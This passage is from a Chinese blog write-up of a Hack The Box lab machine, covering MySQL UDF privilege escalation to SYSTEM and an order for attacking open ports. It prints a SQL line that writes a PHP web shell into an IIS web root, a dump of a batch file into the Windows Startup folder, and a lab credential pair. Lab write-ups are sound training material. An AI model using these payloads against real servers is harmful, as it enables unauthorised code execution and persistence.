+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">select</span> version(), <span class="keyword">user</span>(), @<span class="variable">@secure_file_priv</span>, @<span class="variable">@plugin_dir</span>, @<span class="variable">@datadir</span>;</span><br><span class="line"><span class="keyword">show</span> grants <span class="keyword">for</span> <span class="built_in">current_user</span>();</span><br></pre></td></tr></table></figure>
+
+<p><code>@@secure_file_priv</code> 为 <code>NULL</code> 表示不能 <code>LOAD_FILE</code>&#x2F;<code>INTO OUTFILE</code>——很多人到这里就放弃了，以为没戏。<strong>但 <code>NULL</code> 只约束文件读写，不约束 UDF</strong>，后者走的是 <code>LoadLibrary</code>，是完全独立的通道。这是本题最值得记住的一点。</p>
+<p>如果 MySQL 版本老、或者 <code>secure_file_priv</code> 指向一个可写目录，还有一条更简单的：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">select</span> <span class="string">&#x27;&lt;?php system($_GET[0]); ?&gt;&#x27;</span> <span class="keyword">into</span> outfile <span class="string">&#x27;C:\\inetpub\\wwwroot\\s.php&#x27;</span>;</span><br></pre></td></tr></table></figure>
+
+<p>以及可写的启动项（需要 <code>FILE</code> 权限）：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">select</span> <span class="number">0</span>x... <span class="keyword">into</span> dumpfile <span class="string">&#x27;C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\a.bat&#x27;</span>;</span><br></pre></td></tr></table></figure>
+
+<p><strong>UDF 提权的三个前提</strong>，缺一不可，按顺序验：</p>
+<ol>
+<li>服务身份是不是 SYSTEM&#x2F;Administrator → <code>sc qc MySQL80</code> 看 <code>SERVICE_START_NAME</code></li>
+<li><code>plugin_dir</code> 是否可写 → <code>icacls C:\MySQL\lib\plugin</code></li>
+<li>当前 SQL 用户是否有 <code>CREATE</code> + <code>FILE</code> + <code>SUPER</code> → <code>show grants</code></li>
+</ol>
+<p>三条都满足，<code>CREATE FUNCTION ... SONAME</code> 就直接在 mysqld 进程里跑代码，<strong>进程是 SYSTEM，代码就是 SYSTEM</strong>。本题的完整过程见第 6 章。</p>
+<blockquote>
+<p>如果只开了 33060 而 3306 没开，可以用 MySQL Shell（<code>mysqlsh</code>）或 <code>mysqlx</code> 客户端连：<code>mysqlsh --mysqlx -h &lt;ip&gt; -P 33060 -u root</code>。这也是为什么扫全端口很重要。</p>
+</blockquote>
+<h3 id="一张「先打哪个」的决策流"><a href="#一张「先打哪个」的决策流" class="headerlink" title="一张「先打哪个」的决策流"></a>一张「先打哪个」的决策流</h3><p>端口都扫出来之后，不要按端口号顺序走，按<strong>成功率</strong>走：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">有新凭据？</span><br><span class="line"> ├─ 是 → 先测 WinRM(5985) → 再测 SMB(445) → 再测 RDP(3389)</span><br><span class="line"> │         快、静、无 GUI 依赖，按这个顺序</span><br><span class="line"> └─ 否 → 有 Web 服务？</span><br><span class="line">           ├─ 是 → 打 Web（自研服务优先，目录爆破 + 接口鉴权测试）</span><br><span class="line">           └─ 否 → 只能靠匿名协议：RPC 枚举、SMB 空会话、SNMP、LDAP</span><br><span class="line">                    </span><br><span class="line">Web 上拿到凭据 → 回到「有新凭据」分支</span><br><span class="line">有桌面（RDP）→ 枚举本地配置（ProgramData / 服务 / 计划任务）→ 提权</span><br></pre></td></tr></table></figure>
+
+<p>三条经验：</p>
+<ol>
+<li><strong>凭据到手后，协议按「WinRM → SMB → RDP」的顺序试</strong>。前两个能跑命令，第三个只能看桌面；但本题反过来——因为账户权限不够，前两个全挂，RDP 反而成了唯一入口。<strong>所以「挂了不代表凭据错」，一定要交叉验证。</strong></li>
+<li><strong>filtered 的端口是明确信号，不是障碍</strong>。它告诉你「这条路被堵死了」，省下你去试 wmiexec&#x2F;psexec 的半小时。</li>
+<li><strong>自研 HTTP 服务永远先打</strong>。IIS&#x2F;nginx 有成熟基线，自研服务没有——鉴权、CORS、错误处理、接口权限，每一处都可能是入口。</li>
+</ol>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://luaihua.github.io">忆念</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://luaihua.github.io/2026/12/05/HTB-Touch-DeviceHub%E5%BA%8F%E5%88%97%E5%8F%B7%E6%B3%84%E9%9C%B2%E5%88%B0Kiosk%E9%80%83%E9%80%B8%E4%B8%8EMySQL-UDF%E6%8F%90%E6%9D%83/">https://luaihua.github.io/2026/12/05/HTB-Touch-DeviceHub%E5%BA%8F%E5%88%97%E5%8F%B7%E6%B3%84%E9%9C%B2%E5%88%B0Kiosk%E9%80%83%E9%80%B8%E4%B8%8EMySQL-UDF%E6%8F%90%E6%9D%83/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://luaihua.github.io" target="_blank">Hello World</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/HTB/">HTB</a><a class="post-meta__tags" href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/">渗透测试</a><a class="post-meta__tags" href="/tags/%E6%8F%90%E6%9D%83/">提权</a><a class="post-meta__tags" href="/tags/MySQL/">MySQL</a><a class="post-meta__tags" href="/tags/kiosk/">kiosk</a><a class="post-meta__tags" href="/tags/UDF/">UDF</a><a class="post-meta__tags" href="/tags/Windows/">Windows</a><a class="post-meta__tags" href="/tags/%E8%AE%BE%E5%A4%87%E7%AE%A1%E7%90%86/">设备管理</a></div><div class="post-share"><div class="social-share" data-image="/images/tx6.png" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related full-width" href="/2026/11/30/HTB-Cap-IDOR%E6%8A%93%E5%8C%85%E6%B3%84%E9%9C%B2%E5%87%AD%E6%8D%AE%E5%88%B0cap_setuid%E6%8F%90%E6%9D%83/" title="HTB Cap：IDOR 抓包泄露凭据 + cap_setuid 提权"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">HTB Cap：IDOR 抓包泄露凭据 + cap_setuid 提权</div></div><div class="info-2"><div class="info-item-1"> 0. 攻击链全貌123456789101121/tcp  vsftpd 3.0.3          ← 无 chroot，能逛全盘22/tcp  OpenSSH 8.2p180/tcp  Gunicorn (Flask)      ← Security Dashboard  └─ /capture 触发 5 秒抓包，302 到 /data/&#123;id&#125;        └─ /download/&#123;id&#125; 无归属校验（IDOR）              └─ id=0 是固化的历史快照，2021-05-14 的 FTP 会话                    └─ Wireshark 过滤 ftp，帧 40 读出 nathan:Buck3tH4TF0RM3!                          ├─ FTP 登入 → get user.txt        ← user flag                          └─ 同口令 SSH 登入 → getcap -r /                     ...</div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/2026/11/30/HTB-Cap-IDOR%E6%8A%93%E5%8C%85%E6%B3%84%E9%9C%B2%E5%87%AD%E6%8D%AE%E5%88%B0cap_setuid%E6%8F%90%E6%9D%83/" title="HTB Cap：IDOR 抓包泄露凭据 + cap_setuid 提权"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-11-30</div><div class="info-item-2">HTB Cap：IDOR 抓包泄露凭据 + cap_setuid 提权</div></div><div class="info-2"><div class="info-item-1"> 0. 攻击链全貌123456789101121/tcp  vsftpd 3.0.3          ← 无 chroot，能逛全盘22/tcp  OpenSSH 8.2p180/tcp  Gunicorn (Flask)      ← Security Dashboard  └─ /capture 触发 5 秒抓包，302 到 /data/&#123;id&#125;        └─ /download/&#123;id&#125; 无归属校验（IDOR）              └─ id=0 是固化的历史快照，2021-05-14 的 FTP 会话                    └─ Wireshark 过滤 ftp，帧 40 读出 nathan:Buck3tH4TF0RM3!                          ├─ FTP 登入 → get user.txt        ← user flag                          └─ 同口令 SSH 登入 → getcap -r /                     ...</div></div></div></a><a class="pagination-related" href="/2026/11/29/HTB-DoubleTake-SSH%E8%AE%A4%E8%AF%81%E7%BB%95%E8%BF%87%E5%88%B0Docker%E8%A7%A3%E5%8E%8B%E6%8F%90%E6%9D%83/" title="HTB DoubleTake：SSHole 认证绕过 + Docker 解压提权"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-11-29</div><div class="info-item-2">HTB DoubleTake：SSHole 认证绕过 + Docker 解压提权</div></div><div class="info-2"><div class="info-item-1"> 难度 Easy &#x2F; Linux。这台机器把两个”看起来不该出错的地方”各挖了一个洞：  CVE-2026-123158（SSHole） —— 一个超过 256 字节的密码，就能登进系统账户，不需要知道任何口令； CVE-2026-41567 —— 把容器里的 xz 换掉，Docker daemon 会以宿主机 root 身份替你执行它。  两个都是真实存在的 CVE，都不是”靶场专用 bug”。下面每一步都写了三件事：怎么触发、看到什么才算成功、凭什么判断下一步往哪走。   0. 环境与全局0.1 先纠正一个容易混的点：Kali 有两个 IP很多人第一次连 HTB 会被这里绕住。Kali 上有两块网卡，两个地址各有各的用处： 1ip -4 -o addr show  122: eth0    inet 192.168.57.128/24   ← VMware NAT，虚拟机跟宿主机通信用的5: tun0    inet 10.10.16.195/23     ← HTB OpenVPN 隧道，打靶机走这个  1ip route  123default via 192....</div></div></div></a><a class="pagination-related" href="/2026/04/02/MySQL%E5%91%BD%E4%BB%A4-3/" title="MySQL(3)"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-04-02</div><div class="info-item-2">MySQL(3)</div></div><div class="info-2"><div class="info-item-1">一.用户管理1. 创建用户基本格式1234create user &#x27;username&#x27;@&#x27;localhost&#x27; identified by &#x27;password&#x27;;#&#x27;username&#x27;表示安创建的用尸的用尸名#&#x27;localhost&#x27;表示用户可以通过连接到MySQL服务器的本地主机,用‘%’表示允许来自任何主机的连接。#&#x27;password&#x27;表示要创建的用户的密码 2. 删除用户基本格式12drop user &#x27;username&#x27;@&#x27;localhost&#x27;;#&#x27;username&#x27;表示要删除的用户名 3. 赋予用户权限基本格式1234grant 权限 on 数据库名.表名 to 用户名@主机名# 多个权限之间用逗号隔开# 数据库名和表名用*代替分别代表所有数据库和所有表# all privileges 表示赋予所有权限 实例12GRANT SELECT, INSERT ON database_name.tabl...</div></div></div></a><a class="pagination-related" href="/2026/03/29/MySQL%E5%91%BD%E4%BB%A4/" title="MySQL命令(1)"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-03-29</div><div class="info-item-2">MySQL命令(1)</div></div><div class="info-2"><div class="info-item-1">一.创建数据库1. 直接创建数据库（默认字符集和排序规则）1create database 数据库名;  2. 判断数据库是否存在，不存在则创建1create database if not exists 数据库名;  3. 指定字符集创建数据库1create database 数据库名 character set 字符集;  4. 指定字符集和排序规则创建数据库1create database 数据库名 character set 字符集 collate 排序规则;  字符集种类 utf8mb3（支持中文，过时） utf8mb4（支持emoji表情，mysql8.0默认字符集）  排序规则种类 utf8mb3_general_ci（支持中文，过时） utf8mb4_general_ci（支持emoji表情，大小写敏感排序） utf8mb4_ai_ci（支持emoji表情，unicode排序,大小写和重音敏感排序,mysql8.0默认排序规则） utf8mb4_as_ci（支持emoji表情，unicode排序，大小写和重音敏感排序）  注意:创建数据库时，字符集和排序规则必须一...</div></div></div></a><a class="pagination-related" href="/2026/03/29/MySQL%E7%9A%84%E9%85%8D%E7%BD%AE/" title="MySQL的配置"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-03-29</div><div class="info-item-2">MySQL的配置</div></div><div class="info-2"><div class="info-item-1">一.下载从MySQL官网上下载第二个文件（约550MB） 下载完后跟着系统默认指示操作（在指定文件存放地址的时候最好不要放在c盘（系统盘），MySQL后期占用内存大）操作完后点击finish按钮即下载完成二.配置环境变量刚下载完后是无法通过终端直接连接MySQL数据库的，要把MySQL设置成环境变量才行先进入高级系统设置，在进入环境变量，在系统变量中新建变量，命名MySQL_Home(随意命名)，变量值为C:\Program Files\MySQL\MySQL Server 8.0 再编辑系统变量里的Path变量，新建一个变量%MySQL_Home%\bin(用%包裹刚创建的MySQL_Home变量可直接代表路径) 注意：如果Path变量里已经有了类似于phpstudy集成环境自带的MySQL,一定要把新建的MySQL变量放在其前面，不然系统会优先调用phpstudy集成环境自带的MySQL客户端，导致客户端与服务端不匹配，ssh无法认证，从而无法连接数据库。（之前因为这个问题在实验室卡了一个下午加一晚上）  在完成以上配置后就可以通过终端直接连接MySQL了 三.安装可视化工具...</div></div></div></a><a class="pagination-related" href="/2026/04/11/sql%E6%B3%A8%E5%85%A5/" title="sql注入一"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-04-11</div><div class="info-item-2">sql注入一</div></div><div class="info-2"><div class="info-item-1">一.判断数字型和字符型sql注入 在表单数据后添加 and 1&#x3D;1&#x2F;1&#x3D;2&#x2F;3-1如果无论1&#x3D;1或1&#x3D;2都能正常登录，说明是字符型sql注入，否则是数字型sql注入。  以上两个1&#x3D;1和1&#x3D;2都能正常登录，说明是字符型sql注入二.查找注点 在字符型注入表单数据前面或后面加上’ ,” ,’) ,”) 查看引号的包裹方式  三.判断查询的列数 因为union合并的两个查询语句列数必须相同，所以必须查询系统表的列数，然后使注入的sql语句列数与系统表的列数相同。先从大到小以二分法试，直到试对。 查询的函数为group by h和 order by (推荐用group by,更不容易被防火墙拦截) 以上一直查询到3列才显示结果，说明查询的列数是3列。注意：第一个查询结果无效，比如select 1，2，3 只会显示2，3结果。四.使注入命令的执行结果能正常显示 在注入后系统只会显示union查询的前一个查询的结果，所以要使前一个查询无效，让前一个查询的结果为空，一般把前一个查询的id设为一个不存在的id（0，...</div></div></div></a></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/images/tx6.png" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/ loading='lazy'></div><div class="author-info-name">忆念</div><div class="author-info-description"></div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">44</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">41</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">0</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/luaihua/luaihua.github.io"><i class="fab fa-github"></i><span>我的GitHub</span></a></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">欢迎来到我的博客</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#0-%E6%94%BB%E5%87%BB%E9%93%BE%E5%85%A8%E8%B2%8C"><span class="toc-number">1.</span> <span class="toc-text">0. 攻击链全貌</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#1-%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86"><span class="toc-number">2.</span> <span class="toc-text">1. 信息收集</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#1-1-%E7%AB%AF%E5%8F%A3%E6%89%AB%E6%8F%8F"><span class="toc-number">2.1.</span> <span class="toc-text">1.1 端口扫描</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#2-Web-%E6%9E%9A%E4%B8%BE%EF%BC%888443%EF%BC%89"><span class="toc-number">3.</span> <span class="toc-text">2. Web 枚举（8443）</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#2-1-%E7%9B%AE%E5%BD%95%E7%88%86%E7%A0%B4"><span class="toc-number">3.1.</span> <span class="toc-text">2.1 目录爆破</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-2-api-status%EF%BC%9A%E6%9C%AA%E6%8E%88%E6%9D%83%E4%BF%A1%E6%81%AF%E6%B3%84%E9%9C%B2"><span class="toc-number">3.2.</span> <span class="toc-text">2.2 &#x2F;api&#x2F;status：未授权信息泄露</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-3-%E5%BA%8F%E5%88%97%E5%8F%B7%E5%B0%B1%E6%98%AF%E5%AF%86%E7%A0%81"><span class="toc-number">3.3.</span> <span class="toc-text">2.3 序列号就是密码</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-4-Dashboard-%E6%B3%84%E9%9C%B2-KioskUser-%E5%87%AD%E6%8D%AE"><span class="toc-number">3.4.</span> <span class="toc-text">2.4 Dashboard 泄露 KioskUser 凭据</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#3-%E5%87%AD%E6%8D%AE%E9%AA%8C%E8%AF%81%EF%BC%9AWinRM-%E6%8B%92%E7%BB%9D%EF%BC%8CRDP-%E5%8F%AF%E7%94%A8"><span class="toc-number">4.</span> <span class="toc-text">3. 凭据验证：WinRM 拒绝，RDP 可用</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#4-%E7%AA%81%E7%A0%B4-Kiosk%EF%BC%9A%E4%BB%8E%E5%9B%BE%E5%BD%A2%E7%95%8C%E9%9D%A2%E6%8B%BF%E5%88%B0-cmd"><span class="toc-number">5.</span> <span class="toc-text">4. 突破 Kiosk：从图形界面拿到 cmd</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#4-1-%E4%BB%8E-RDP-%E8%BF%9B%E5%85%A5-kiosk"><span class="toc-number">5.1.</span> <span class="toc-text">4.1 从 RDP 进入 kiosk</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#4-2-%E4%B8%A4%E6%9D%A1%E4%B8%9A%E5%8A%A1%E6%B5%81%E9%83%BD%E5%8D%A1%E5%9C%A8%E2%80%9D%E6%89%AB%E6%8F%8F%E2%80%9D%E4%B8%8A"><span class="toc-number">5.2.</span> <span class="toc-text">4.2 两条业务流都卡在”扫描”上</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#4-3-%E5%88%B6%E9%80%A0%E5%BC%82%E5%B8%B8%EF%BC%9A%E5%85%B3%E6%8E%89%E6%89%AB%E6%8F%8F%E4%BB%AA"><span class="toc-number">5.3.</span> <span class="toc-text">4.3 制造异常：关掉扫描仪</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#4-4-%E5%BC%B9%E7%AA%97-%E2%86%92-Edge-%E2%86%92-Ctrl-O"><span class="toc-number">5.4.</span> <span class="toc-text">4.4 弹窗 → Edge → Ctrl+O</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#5-%E6%9D%83%E9%99%90%E6%9E%9A%E4%B8%BE"><span class="toc-number">6.</span> <span class="toc-text">5. 权限枚举</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#5-1-%E5%85%88%E7%9C%8B%E6%9D%83%E9%99%90%EF%BC%8C%E5%86%B3%E5%AE%9A%E6%95%B4%E6%9D%A1%E8%B7%AF%E7%BA%BF"><span class="toc-number">6.1.</span> <span class="toc-text">5.1 先看权限，决定整条路线</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#5-2-%E8%BF%9B%E7%A8%8B%E4%B8%8E%E7%AB%AF%E5%8F%A3"><span class="toc-number">6.2.</span> <span class="toc-text">5.2 进程与端口</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#5-3-%E5%85%B3%E9%94%AE%E5%8F%91%E7%8E%B0%EF%BC%9AProgramData-%E9%87%8C%E7%9A%84%E6%98%8E%E6%96%87%E5%AF%86%E7%A0%81"><span class="toc-number">6.3.</span> <span class="toc-text">5.3 关键发现：ProgramData 里的明文密码</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#6-MySQL-UDF-%E6%8F%90%E6%9D%83"><span class="toc-number">7.</span> <span class="toc-text">6. MySQL UDF 提权</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#6-1-%E5%85%88%E7%A1%AE%E8%AE%A4%E4%B8%89%E4%B8%AA%E5%89%8D%E6%8F%90"><span class="toc-number">7.1.</span> <span class="toc-text">6.1 先确认三个前提</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#6-2-udf64-dll-%E5%88%B0%E5%BA%95%E6%98%AF%E4%BB%80%E4%B9%88"><span class="toc-number">7.2.</span> <span class="toc-text">6.2 udf64.dll 到底是什么</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#6-3-%E4%B8%BA%E4%BB%80%E4%B9%88%E8%BF%99%E6%9D%A1%E9%93%BE%E8%83%BD%E5%88%B0-SYSTEM"><span class="toc-number">7.3.</span> <span class="toc-text">6.3 为什么这条链能到 SYSTEM</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#6-4-MySQL-%E7%9A%84-UDF-%E6%9C%BA%E5%88%B6%EF%BC%88%E4%B8%BA%E4%BB%80%E4%B9%88-CREATE-FUNCTION-%E5%B0%B1%E8%83%BD%E5%8A%A0%E8%BD%BD%E4%BB%BB%E6%84%8F%E4%BB%A3%E7%A0%81%EF%BC%89"><span class="toc-number">7.4.</span> <span class="toc-text">6.4 MySQL 的 UDF 机制（为什么 CREATE FUNCTION 就能加载任意代码）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#6-5-%E6%93%8D%E4%BD%9C%E6%AD%A5%E9%AA%A4"><span class="toc-number">7.5.</span> <span class="toc-text">6.5 操作步骤</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#6-6-%E5%9D%91%E4%B8%80%EF%BC%9A%E5%8F%8D%E6%96%9C%E6%9D%A0%E8%A2%AB%E8%BD%AC%E4%B9%89%E5%90%9E%E6%8E%89"><span class="toc-number">7.6.</span> <span class="toc-text">6.6 坑一：反斜杠被转义吞掉</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#6-7-%E5%9D%91%E4%BA%8C%EF%BC%9A%E7%BB%93%E6%9E%9C%E5%8F%98%E6%88%90-0x-%E5%8D%81%E5%85%AD%E8%BF%9B%E5%88%B6%E4%B8%B2"><span class="toc-number">7.7.</span> <span class="toc-text">6.7 坑二：结果变成 0x 十六进制串</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#6-8-%E7%BB%93%E6%9E%9C"><span class="toc-number">7.8.</span> <span class="toc-text">6.8 结果</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#7-%E9%98%B2%E5%BE%A1%E8%A7%86%E8%A7%92%EF%BC%9A%E6%AF%8F%E4%B8%AA%E7%8E%AF%E8%8A%82%E8%AF%A5%E6%9C%89%E4%BB%80%E4%B9%88%E6%8E%A7%E5%88%B6"><span class="toc-number">8.</span> <span class="toc-text">7. 防御视角：每个环节该有什么控制</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E9%99%84%EF%BC%9A%E5%9D%91%E4%BD%8D%E9%80%9F%E6%9F%A5%E8%A1%A8"><span class="toc-number">9.</span> <span class="toc-text">附：坑位速查表</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E9%99%84%EF%BC%9A%E6%96%B9%E6%B3%95%E8%AE%BA%E6%80%BB%E7%BB%93"><span class="toc-number">10.</span> <span class="toc-text">附：方法论总结</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E9%99%84%EF%BC%9A%E7%AB%AF%E5%8F%A3%E9%80%90%E4%B8%AA%E6%8B%86%E8%A7%A3%E2%80%94%E2%80%94%E6%AF%8F%E4%B8%AA%E7%AB%AF%E5%8F%A3%E6%AD%A3%E5%B8%B8%E8%AF%A5%E6%80%8E%E4%B9%88%E6%89%93"><span class="toc-number">11.</span> <span class="toc-text">附：端口逐个拆解——每个端口正常该怎么打</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#135-tcp-%E2%80%94-MSRPC"><span class="toc-number">11.1.</span> <span class="toc-text">135&#x2F;tcp — MSRPC</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#139-445-tcp-%E2%80%94-SMB%EF%BC%88%E6%9C%AC%E9%A2%98%E8%A2%AB-filter%EF%BC%89"><span class="toc-number">11.2.</span> <span class="toc-text">139&#x2F;445&#x2F;tcp — SMB（本题被 filter）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3389-tcp-%E2%80%94-RDP"><span class="toc-number">11.3.</span> <span class="toc-text">3389&#x2F;tcp — RDP</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#5985-tcp-%E2%80%94-WinRM"><span class="toc-number">11.4.</span> <span class="toc-text">5985&#x2F;tcp — WinRM</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#8443-tcp-%E2%80%94-HTTP%EF%BC%88%E6%9C%AC%E9%A2%98%E5%85%A5%E5%8F%A3%EF%BC%89"><span class="toc-number">11.5.</span> <span class="toc-text">8443&#x2F;tcp — HTTP（本题入口）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3306-33060-tcp-%E2%80%94-MySQL"><span class="toc-number">11.6.</span> <span class="toc-text">3306 &#x2F; 33060&#x2F;tcp — MySQL</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%B8%80%E5%BC%A0%E3%80%8C%E5%85%88%E6%89%93%E5%93%AA%E4%B8%AA%E3%80%8D%E7%9A%84%E5%86%B3%E7%AD%96%E6%B5%81"><span class="toc-number">11.7.</span> <span class="toc-text">一张「先打哪个」的决策流</span></a></li></ol></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/12/05/HTB-Touch-DeviceHub%E5%BA%8F%E5%88%97%E5%8F%B7%E6%B3%84%E9%9C%B2%E5%88%B0Kiosk%E9%80%83%E9%80%B8%E4%B8%8EMySQL-UDF%E6%8F%90%E6%9D%83/" title="HTB Touch：DeviceHub 序列号泄露 → 突破 Kiosk → MySQL UDF 提权">HTB Touch：DeviceHub 序列号泄露 → 突破 Kiosk → MySQL UDF 提权</a><time datetime="2026-12-05T07:30:00.000Z" title="发表于 2026-12-05 15:30:00">2026-12-05</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/30/HTB-Cap-IDOR%E6%8A%93%E5%8C%85%E6%B3%84%E9%9C%B2%E5%87%AD%E6%8D%AE%E5%88%B0cap_setuid%E6%8F%90%E6%9D%83/" title="HTB Cap：IDOR 抓包泄露凭据 + cap_setuid 提权">HTB Cap：IDOR 抓包泄露凭据 + cap_setuid 提权</a><time datetime="2026-11-30T14:30:00.000Z" title="发表于 2026-11-30 22:30:00">2026-11-30</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/29/HTB-DoubleTake-SSH%E8%AE%A4%E8%AF%81%E7%BB%95%E8%BF%87%E5%88%B0Docker%E8%A7%A3%E5%8E%8B%E6%8F%90%E6%9D%83/" title="HTB DoubleTake：SSHole 认证绕过 + Docker 解压提权">HTB DoubleTake：SSHole 认证绕过 + Docker 解压提权</a><time datetime="2026-11-29T13:40:00.000Z" title="发表于 2026-11-29 21:40:00">2026-11-29</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/09/09/NoLogin-%E9%9D%99%E6%80%81%E6%A8%A1%E6%9D%BF%E6%B3%84%E9%9C%B2%E9%9A%90%E8%97%8F%E6%8E%A5%E5%8F%A3/" title="NoLogin(静态模板泄露隐藏接口)">NoLogin(静态模板泄露隐藏接口)</a><time datetime="2026-09-09T07:00:00.000Z" title="发表于 2026-09-09 15:00:00">2026-09-09</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/08/17/HTTP%E8%AF%B7%E6%B1%82%E8%B5%B0%E7%A7%81-CL.TE%E4%B8%8ETE.TE-%E9%BB%91%E5%B8%82smuggling%E9%A2%98%E8%A7%A3/" title="HTTP请求走私-CL.TE与TE.TE(黑市smuggling题解)">HTTP请求走私-CL.TE与TE.TE(黑市smuggling题解)</a><time datetime="2026-08-17T13:00:00.000Z" 